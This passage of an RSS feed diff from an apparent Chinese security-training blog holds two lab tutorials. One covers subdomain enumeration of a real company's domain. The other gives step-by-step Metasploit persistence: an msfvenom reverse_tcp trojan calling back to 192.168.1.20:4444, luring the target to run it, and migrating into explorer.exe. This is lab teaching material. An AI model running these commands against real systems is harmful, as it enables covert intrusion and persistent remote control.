+<h4 id="2-执行命令cd-sublist3r-master进入该目录下执行命令python-sublist3rpy--d-qianxincom--o-qianxintxt-d枚举指定域名的子域名-o将结果保存为文本文件枚举qianxincom的子域名并将结果保存至qianxintxt文件中如图所示">（2） 执行命令cd Sublist3r-master，进入该目录下，执行命令python sublist3r.py -d qianxin.com -o qianxin.txt（-d，枚举指定域名的子域名；-o，将结果保存为文本文件），枚举qianxin.com的子域名，并将结果保存至qianxin.txt文件中，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-67cd4f286a64.webp">
+        <img src="/images/security/sec-67cd4f286a64.webp"
+             alt="信息收集：域名发现：（2） 执行命令cd Sublist3r-master，进入该目录下，执行命令python sub…"
+             
+             loading="lazy" decoding="async" width="1042" height="931"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令cat-qianxintxt查看保存的子域名如图所示">（3） 执行命令cat qianxin.txt，查看保存的子域名，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d7db2b2f92f6.webp">
+        <img src="/images/security/sec-d7db2b2f92f6.webp"
+             alt="信息收集：域名发现：（3） 执行命令cat qianxin.txt，查看保存的子域名，如图所示。 配图 9"
+             
+             loading="lazy" decoding="async" width="649" height="963"/>
+    </a>
+</div>
+</p>
+<h3 id="4-通过证书透明性信息发现子域名">4. 通过证书透明性信息发现子域名</h3><h4 id="1-证书透明性进行域名信息收集一般使用ct日志搜索引擎进行域名信息收集常用的有httpscrtsh由于实训环境网络限制我们可以在本地访问">（1） 证书透明性进行域名信息收集，一般使用CT日志搜索引擎进行域名信息收集，常用的有https://crt.sh/，由于实训环境网络限制，我们可以在本地访问。</h4><h4 id="2-在浏览器地址栏中输入httpscrtsh在页面的搜索框中输入你想要查询的域名比如qianxincom在单击search按钮即可如图所示搜索结果如图所示">（2） 在浏览器地址栏中输入https://crt.sh/，在页面的搜索框中输入你想要查询的域名，比如qianxin.com，在单击Search按钮即可，如图所示。搜索结果如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f25f4a96064f.webp">
+        <img src="/images/security/sec-f25f4a96064f.webp"
+             alt="信息收集：域名发现：（2） 在浏览器地址栏中输入https://crt.sh/，在页面的搜索框中输入你想要查询的域名…"
+             
+             loading="lazy" decoding="async" width="1440" height="363"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b698e62a3036.webp">
+        <img src="/images/security/sec-b698e62a3036.webp"
+             alt="信息收集：域名发现：（2） 在浏览器地址栏中输入https://crt.sh/，在页面的搜索框中输入你想要查询的域名…"
+             
+             loading="lazy" decoding="async" width="1440" height="860"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>使用 Metasploit 维持权限</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8metasploit%E7%BB%B4%E6%8C%81%E6%9D%83%E9%99%90/</link>
+      <pubDate>Sun, 08 Mar 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E4%BD%BF%E7%94%A8metasploit%E7%BB%B4%E6%8C%81%E6%9D%83%E9%99%90/</guid>
+      <description>通过学习Metasploit工具实现利用Metasploit维持权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过学习Metasploit工具实现利用Metasploit维持权限。</p>
+<h2 id="知识点">【知识点】</h2><p>Metasploit。</p>
+<h2 id="实验原理">【实验原理】</h2><p>Metasploit框架是一套针对远程主机进行开发和执行“exploit代码”的工具。在网络安全的行业内可谓是人人皆知，在免杀方面与Cobalt Strike相差无几。本实验主要以msfvenom为主通过其经典的免杀方式进行介绍，msfvenom是msfpayload和msfencode的结合体，可利用msfvenom生成木马程序，并在目标机上执行，在本地监听上线。
+Metasploit自带的后门有两种方式启动，一种是通过启动项启动（persistence），另一种是通过服务启动（metsvc）。另外还可以通过persistence_exe自定义后门文件。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端： kali2020主机<em>1台、windows2008主机</em>1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>Metasploit</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c7270b46d946.webp">
+        <img src="/images/security/sec-c7270b46d946.webp"
+             alt="使用 Metasploit 维持权限：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="522" height="182"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>使用Metasploit进程注入维持权限。</li>
+<li>使用Metasploit通过AutoRunScript维持权限。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-使用metasploit进程注入维持权限">1. 使用Metasploit进程注入维持权限</h3><h4 id="1-登录拓扑图左侧的攻击端主机用户名密码rootcom1234右击桌面空白处单击快捷菜单中open-terminal-here选项打开终端如图所示执行命令msfvenom--p-windowsmeterpreterreverse_tcp-lhost192168120-lport4444--f-exe--o-shellexe使用msfvenom生成shellexe木马文件如图所示">（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，单击快捷菜单中Open Terminal Here选项，打开终端，如图所示。执行命令msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.1.20 lport=4444 -f exe -o shell.exe，使用msfvenom生成shell.exe木马文件，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="使用 Metasploit 维持权限：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-11b6f5705352.webp">
+        <img src="/images/security/sec-11b6f5705352.webp"
+             alt="使用 Metasploit 维持权限：（1） 登录拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右…"
+             
+             loading="lazy" decoding="async" width="1383" height="357"/>
+    </a>
+</div>
+</p>
+<h4 id="2-在木马程序的目录中使用python开启一个简单的web服务执行命令python--m-simplehttpserver-8080开启端口为8080的web服务如图所示">（2） 在木马程序的目录中，使用Python开启一个简单的web服务。执行命令python -m SimpleHTTPServer 8080，开启端口为8080的web服务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-00e62b0d15d2.webp">
+        <img src="/images/security/sec-00e62b0d15d2.webp"
+             alt="使用 Metasploit 维持权限：（2） 在木马程序的目录中，使用Python开启一个简单的web服务。执行命令p…"
+             
+             loading="lazy" decoding="async" width="592" height="132"/>
+    </a>
+</div>
+</p>
+<h4 id="3-重新打开一个终端执行命令msfconsole进入msf控制台进行监听如图所示执行命令use-exploitmultihandler加载handler模块执行命令set-payload-windowsmeterpreterreverse_tcp设置payload执行命令show-options查看需要设置的参数如图所示需要设置攻击端的ip端口号">（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，进行监听，如图所示。执行命令use exploit/multi/handler，加载handler模块。执行命令set payload windows/meterpreter/reverse_tcp，设置payload。执行命令show options，查看需要设置的参数，如图所示，需要设置攻击端的IP、端口号。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9094ebd9d694.webp">
+        <img src="/images/security/sec-9094ebd9d694.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，进行监…"
+             
+             loading="lazy" decoding="async" width="1308" height="979"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-185c40878765.webp">
+        <img src="/images/security/sec-185c40878765.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，进行监…"
+             
+             loading="lazy" decoding="async" width="1369" height="733"/>
+    </a>
+</div>
+</p>
+<h4 id="4-执行命令set-lhost-192168120set-lport-4444设置攻击端的ip地址与端口号再执行命令exploit或者run开始攻击如图所示">（4） 执行命令set lhost 192.168.1.20、set lport 4444，设置攻击端的IP地址与端口号。再执行命令exploit或者run，开始攻击，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1a6aac61a4f2.webp">
+        <img src="/images/security/sec-1a6aac61a4f2.webp"
+             alt="使用 Metasploit 维持权限：（4） 执行命令set lhost 192.168.1.20、set lport…"
+             
+             loading="lazy" decoding="async" width="856" height="237"/>
+    </a>
+</div>
+</p>
+<h4 id="5-诱骗目标主机下载木马程序登录拓扑图右侧的目标主机用户名密码administratorcom1234双击桌面左侧的goole-chrome图标打开浏览器访问攻击端的web站点1921681208080单击shellexe将其下载至本地并运行如图所示">（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Administrator/com.1234。双击桌面左侧的Goole Chrome图标，打开浏览器访问攻击端的web站点192.168.1.20:8080，单击shell.exe，将其下载至本地并运行，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-79c68a617523.webp">
+        <img src="/images/security/sec-79c68a617523.webp"
+             alt="使用 Metasploit 维持权限：（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Adm…"
+             
+             loading="lazy" decoding="async" width="810" height="340"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-19e0ffb9bb58.webp">
+        <img src="/images/security/sec-19e0ffb9bb58.webp"
+             alt="使用 Metasploit 维持权限：（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Adm…"
+             
+             loading="lazy" decoding="async" width="685" height="169"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e408b38b703c.webp">
+        <img src="/images/security/sec-e408b38b703c.webp"
+             alt="使用 Metasploit 维持权限：（5） 诱骗目标主机下载木马程序。登录拓扑图右侧的目标主机，用户名/密码：Adm…"
+             
+             loading="lazy" decoding="async" width="1339" height="628"/>
+    </a>
+</div>
+</p>
+<h4 id="6-返回攻击端看到shell反弹成功执行命令ifconfig查看确实为目标主机的ip如图所示">（6） 返回攻击端，看到shell反弹成功，执行命令ifconfig，查看确实为目标主机的IP，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-773cc92c8be2.webp">
+        <img src="/images/security/sec-773cc92c8be2.webp"
+             alt="使用 Metasploit 维持权限：（6） 返回攻击端，看到shell反弹成功，执行命令ifconfig，查看确实为…"
+             
+             loading="lazy" decoding="async" width="1440" height="967"/>
+    </a>
+</div>
+</p>
+<h4 id="7-刚获取的meterpreter-shell是极其脆弱和易受攻击的所以获得此shell后的第一步就是将其迁移把它与目标主机中一个稳定的进程绑定在一起而不需要对磁盘进行任何写入操作">（7） 刚获取的meterpreter shell是极其脆弱和易受攻击的，所以获得此shell后的第一步就是将其迁移，把它与目标主机中一个稳定的进程绑定在一起，而不需要对磁盘进行任何写入操作。</h4><h4 id="8-在获取的shell中执行命令ps查看目标主机正在运行的进程如图所示发现explorerexe进程与shellexe进程如图所示explorerexe进程是windows程序管理器进程用于管理windows图形壳非常稳定所以执行命令migrate-12721272为该程序对应的pid值不固定根据实际情况确定将shellexe进程手动迁移到explorerexe进程中如图所示">（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示。发现explorer.exe进程与shell.exe进程，如图所示，explorer.exe进程是windows程序管理器进程，用于管理Windows图形壳，非常稳定。所以执行命令migrate 1272（1272为该程序对应的PID，值不固定，根据实际情况确定），将shell.exe进程手动迁移到explorer.exe进程中，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f610922c5bda.webp">
+        <img src="/images/security/sec-f610922c5bda.webp"
+             alt="使用 Metasploit 维持权限：（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示…"
+             
+             loading="lazy" decoding="async" width="1440" height="540"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ec0fb8b567ba.webp">
+        <img src="/images/security/sec-ec0fb8b567ba.webp"
+             alt="使用 Metasploit 维持权限：（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示…"
+             
+             loading="lazy" decoding="async" width="1440" height="501"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8af699bdb5a9.webp">
+        <img src="/images/security/sec-8af699bdb5a9.webp"
+             alt="使用 Metasploit 维持权限：（8） 在获取的shell中执行命令ps，查看目标主机正在运行的进程，如图所示…"
+             
+             loading="lazy" decoding="async" width="609" height="94"/>
+    </a>
+</div>
+</p>
+<h4 id="9-或者执行命令run-postwindowsmanagemigrate自行迁移进程执行命令getpid查看当前pid已变为644如图所示">（9） 或者执行命令run post/windows/manage/migrate，自行迁移进程。执行命令getpid，查看当前PID，已变为644，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2f8dcab970a3.webp">
+        <img src="/images/security/sec-2f8dcab970a3.webp"
+             alt="使用 Metasploit 维持权限：（9） 或者执行命令run post/windows/manage/migrat…"
+             
+             loading="lazy" decoding="async" width="721" height="274"/>
+    </a>
+</div>
+</p>
+<h3 id="2-使用metasploit通过autorunscript维持权限">2. 使用Metasploit通过AutoRunScript维持权限</h3><h4 id="1-为了更完整的做完以下实验需释放实验环境让实验环境重置首先依旧是获取meterpreter-shell但执行过程中有部分设置不一样此次是通过设置autorunscript直接自动迁移进程达到权限维持的效果">（1） 为了更完整的做完以下实验，需释放实验环境，让实验环境重置。首先依旧是获取meterpreter shell，但执行过程中有部分设置不一样，此次是通过设置AutoRunScript直接自动迁移进程，达到权限维持的效果。</h4><h4 id="2-登录攻击端打开终端执行命令msfvenom--p-windowsmeterpreterreverse_tcp-lhost192168120-lport4444--f-exe--o-shellexe生成shellexe木马文件再执行命令python--m-simplehttpserver-8080在木马所在的目录开启一个简单的web服务如图所示">（2） 登录攻击端，打开终端执行命令msfvenom -p windows/meterpreter/reverse_tcp lhost=192.168.1.20 lport=4444 -f exe -o shell.exe，生成shell.exe木马文件。再执行命令python -m SimpleHTTPServer 8080，在木马所在的目录开启一个简单的web服务，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-40d06b19b401.webp">
+        <img src="/images/security/sec-40d06b19b401.webp"
+             alt="使用 Metasploit 维持权限：（2） 登录攻击端，打开终端执行命令msfvenom -p windows/me…"
+             
+             loading="lazy" decoding="async" width="1440" height="479"/>
+    </a>
+</div>
+</p>
+<h4 id="3-重新打开一个终端执行命令msfconsole进入msf控制台如图所示依次执行命令use-exploitmultihandlerset-payload-windowsmeterpreterreverse_tcpset-lhost-192168120set-lport-4444设置攻击模块与参数再执行命令-set-autorunscript-migrate--n-explorerexe直接自动迁移shell程序进程设置完毕后执行命令run如图所示">（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，如图所示。依次执行命令use exploit/multi/handler、set payload windows/meterpreter/reverse_tcp、set lhost 192.168.1.20、set lport 4444，设置攻击模块与参数，再执行命令 set AutoRunScript migrate -n explorer.exe，直接自动迁移shell程序进程，设置完毕后执行命令run，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-441d7564cb36.webp">
+        <img src="/images/security/sec-441d7564cb36.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，如图所…"
+             
+             loading="lazy" decoding="async" width="1165" height="1126"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-170e092c3d5c.webp">
+        <img src="/images/security/sec-170e092c3d5c.webp"
+             alt="使用 Metasploit 维持权限：（3） 重新打开一个终端，执行命令msfconsole，进入MSF控制台，如图所…"
+             
+             loading="lazy" decoding="async" width="1024" height="315"/>
+    </a>
+</div>
+</p>
+<h4 id="4-登录目标主机打开浏览器访问攻击端web站点1921681208080下载并运行shellexe程序如图所示返回攻击端可查看到终端中shell反弹成功并自动迁移进程如图所示">（4） 登录目标主机，打开浏览器，访问攻击端web站点192.168.1.20:8080，下载并运行shell.exe程序，如图所示。返回攻击端，可查看到终端中shell反弹成功，并自动迁移进程，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-feb5d2081136.webp">
+        <img src="/images/security/sec-feb5d2081136.webp"
+             alt="使用 Metasploit 维持权限：（4） 登录目标主机，打开浏览器，访问攻击端web站点192.168.1.20…"
+             
+             loading="lazy" decoding="async" width="514" height="1197"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6d2dedc6c2fa.webp">
+        <img src="/images/security/sec-6d2dedc6c2fa.webp"
+             alt="使用 Metasploit 维持权限：（4） 登录目标主机，打开浏览器，访问攻击端web站点192.168.1.20…"
+             
+             loading="lazy" decoding="async" width="1440" height="363"/>
+    </a>
+</div>
+</p>
+]]></content:encoded>
+    </item>
+  </channel>
+</rss>
